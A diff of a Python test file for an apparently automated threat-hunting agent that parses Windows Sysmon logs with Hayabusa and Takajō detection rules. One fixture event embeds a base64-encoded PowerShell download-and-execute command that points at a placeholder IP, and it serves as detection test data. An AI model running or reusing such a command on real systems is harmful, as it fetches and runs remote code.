@@ -470,7 +470,8 @@ class TestLangGraphFramework(unittest.TestCase):
             get_triage_scout_tool_schemas,
         )
         self.assertEqual({t["function"]["name"] for t in get_triage_scout_tool_schemas()}, {"get_records_by_ids", "sweep_hypothesis_rules", "submit_triage_brief"})
-        self.assertEqual(len(get_chain_investigator_tool_schemas()), 9)
+        self.assertEqual(len(get_chain_investigator_tool_schemas()), 10)
+        self.assertIn("switch_skill", {t["function"]["name"] for t in get_chain_investigator_tool_schemas()})
         self.assertEqual({t["function"]["name"] for t in get_tactic_mapper_tool_schemas()}, {"get_records_by_ids", "lookup_tactic_guidance", "update_prediction_patch"})
         adj_names = {t["function"]["name"] for t in get_adjudicator_tool_schemas()}
         self.assertEqual(adj_names, {"get_records_by_ids", "expand_exact_corroboration", "audit_graph_isolation", "read_tool_result", "update_prediction_patch"})
@@ -1651,6 +1652,168 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertEqual(seen_roles_t1, ["chain_investigator"])
             h_t1.evidence_store.close()
             ledger2.close()
+
+    def test_22_hayabusa_takajo_union_and_upgraded_skills(self) -> None:
+        import os
+        from unittest.mock import patch
+        from submission_agent.hayabusa_tool import (
+            HayabusaTakajoResult,
+            HayabusaTakajoRunner,
+            extract_hayabusa_ta_ids,
+            find_hayabusa_home,
+            find_takajo_bin,
+            parse_hayabusa_jsonl,
+            parse_takajo_suspicious_csv,
+            xml_event_to_hayabusa_json,
+        )
+        from submission_agent.judgment_helpers import has_unexplained_stage0_leads
+        from submission_agent.skills import (
+            SKILLS_REGISTRY,
+            load_skill_delta,
+            recommend_skills_for_scenario,
+        )
+
+        # 1. XML -> flat JSONL conversion & TA extraction
+        xml_sample = (
+            '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">'
+            "<System>"
+            '<Provider Name="Microsoft-Windows-Sysmon"/>'
+            "<EventID>1</EventID>"
+            '<TimeCreated SystemTime="2026-01-15T10:00:00.000000Z"/>'
+            "<EventRecordID>999</EventRecordID>"
+            "<Channel>Microsoft-Windows-Sysmon/Operational</Channel>"
+            "<Computer>WKS-01.corp.local</Computer>"
+            "</System>"
+            "<EventData>"
+            '<Data Name="Image">C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data>'
+            '<Data Name="CommandLine">powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkALwBhAC4AcABzADEAJwApAA==</Data>'
+            '<Data Name="ParentImage">C:\\Windows\\System32\\cmd.exe</Data>'
+            '<Data Name="User">CORP\\alice</Data>'
+            "</EventData>"
+            "</Event>"
+        )
+        flat = xml_event_to_hayabusa_json(xml_sample, record_id=42)
+        self.assertIsNotNone(flat)
+        self.assertEqual(flat["EventRecordID"], 42)
+        self.assertEqual(flat["EventID"], 1)
+        self.assertEqual(flat["Computer"], "WKS-01.corp.local")
+        self.assertIn("powershell.exe", flat["CommandLine"])
+        self.assertEqual(
+            extract_hayabusa_ta_ids(["Exec", "DefEvas", "LatMov"], ["T1059.001"]),
+            ["TA0002", "TA0005", "TA0008"],
+        )
+
+        # 2. Hayabusa JSONL + Takajō CSV parsing & graceful missing-binary fallback
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            hb_jsonl = root / "hb.jsonl"
+            hb_jsonl.write_text(
+                "\n".join(
+                    [
+                        json.dumps(
+                            {
+                                "Timestamp": "2026-01-15 10:00:00.000 +00:00",
+                                "RuleTitle": "PowerShell Base64 Encoded IEX Cmdlet",
+                                "Level": "high",
+                                "Channel": "Sysmon",
+                                "EventID": 1,
+                                "MitreTactics": ["Exec"],
+                                "MitreTags": ["T1059.001"],
+                                "Details": {"Computer": "WKS-01.corp.local", "RecordID": 42},
+                            }
+                        ),
+                        json.dumps(
+                            {
+                                "Timestamp": "2026-01-15 10:01:00.000 +00:00",
+                                "RuleTitle": "Benign Info Event",
+                                "Level": "info",
+                                "Channel": "Sysmon",
+                                "EventID": 1,
+                                "Details": {"Computer": "WKS-01.corp.local", "RecordID": 43},
+                            }
+                        ),
+                    ]
+                )
+                + "\n",
+                encoding="utf-8",
+            )
+            dets, lookup = parse_hayabusa_jsonl(hb_jsonl, {42: "pr-hb-1", 43: "pr-hb-2"})
+            self.assertEqual(len(dets), 1)
+            self.assertEqual(dets[0]["level"], "high")
+            self.assertEqual(dets[0]["ta_ids"], ["TA0002"])
+            self.assertEqual(dets[0]["matches"][0]["physical_record_id"], "pr-hb-1")
+
+            tk_csv = root / "tk.csv"
+            tk_csv.write_text(
+                "Timestamp,Computer,Level,RuleTitle,Process,CommandLine\n"
+                "2026-01-15 10:00:00.000 +00:00,WKS-01.corp.local,high,Proc Exec,powershell.exe,-enc ...\n",
+                encoding="utf-8",
+            )
+            tk_hits = parse_takajo_suspicious_csv(tk_csv, lookup)
+            self.assertEqual(len(tk_hits), 1)
+            self.assertEqual(tk_hits[0]["physical_record_id"], "pr-hb-1")
+
+            # Live binary check when bundled locally
+            scen_dir = root / "xml_scen"
+            data_dir = scen_dir / "data" / "WKS-01"
+            data_dir.mkdir(parents=True)
+            (data_dir / "sysmon.xml").write_text(xml_sample + "\n", encoding="utf-8")
+            (scen_dir / "Label_Index.json").write_text(
+                json.dumps({"pr-hb-1": {"filepath": "data/WKS-01/sysmon.xml", "linenumber": 1}}),
+                encoding="utf-8",
+            )
+            ls = ScenarioLogStore("xml_scen", scen_dir / "Label_Index.json", scen_dir / "data")
+
+            # Missing binary fallback
+            with patch.dict(os.environ, {"HAYABUSA_HOME": str(root / "missing_hb")}):
+                self.assertIsNone(find_hayabusa_home())
+                missing_res = HayabusaTakajoRunner(ls, root / "hb_missing").scan()
+                self.assertFalse(missing_res.available)
+                self.assertEqual(missing_res.detections, [])
+
+            if find_hayabusa_home() is not None:
+                live_res = HayabusaTakajoRunner(ls, root / "hb_live").scan(timeout_seconds=30)
+                self.assertTrue(live_res.available)
+                self.assertEqual(live_res.xml_events_exported, 1)
+                self.assertGreaterEqual(len(live_res.detections), 1)
+                self.assertEqual(live_res.detections[0]["matches"][0]["physical_record_id"], "pr-hb-1")
+                self.assertIsNotNone(find_takajo_bin())
+
+            # 3. Stage-0 union in LangGraphThreatHunter & has_unexplained_stage0_leads
+            ledger = BudgetLedger(root / "b.db", run_id="r22", hard_limit_rmb=10.0, mode="global", total_scenarios=1)
+            hunter = LangGraphThreatHunter(
+                log_store=ls,
+                llm_client=CompetitionLLMClient(base_url="http://localhost:9999/v1", api_key="test"),
+                workdir=root / "hunter_union",
+                run_id="r22",
+                budget_ledger=ledger,
+            )
+            mock_hb = HayabusaTakajoResult(
+                detections=dets,
+                takajo_hits=tk_hits,
+                available=True,
+                xml_events_exported=1,
+            )
+            with patch("submission_agent.langgraph_agent.HayabusaTakajoRunner.scan", return_value=mock_hb):
+                hunter.node_stage0({})
+            self.assertTrue(hunter.stage0_profile.get("hayabusa_takajo_seeds"))
+            has_unexp, unexp_list = has_unexplained_stage0_leads(hunter.stage0_profile, [])
+            self.assertTrue(has_unexp)
+            self.assertTrue(any(x.startswith(("hayabusa:", "takajo:")) for x in unexp_list))
+            hunter.evidence_store.close()
+            ledger.close()
+
+        # 4. Upgraded skills.py (6 skills, aliases, surface routing, recommendation)
+        self.assertEqual(len(SKILLS_REGISTRY), 6)
+        alias_delta = load_skill_delta("windows_hayabusa_host_hunting", "triage", available_surfaces={"windows": True})
+        self.assertEqual(alias_delta["active_skill"], "host_hunting")
+        self.assertTrue(alias_delta["pivot_axes"])
+        web_redirect = load_skill_delta("web_initial_access_hunting", "check web", available_surfaces={"windows": True, "web": False})
+        self.assertEqual(web_redirect["active_skill"], "host_hunting")
+        self.assertEqual(web_redirect["redirected_from"], "web_initial_access_hunting")
+        rec = recommend_skills_for_scenario({"windows": True, "zeek": True, "multi_host": True}, {"hayabusa_takajo_seeds": [{"rule": "x"}]})
+        self.assertEqual(rec["primary"], "host_hunting")
+        self.assertIn("network_and_lateral_hunting", rec["secondary"])
 
 
 if __name__ == "__main__":
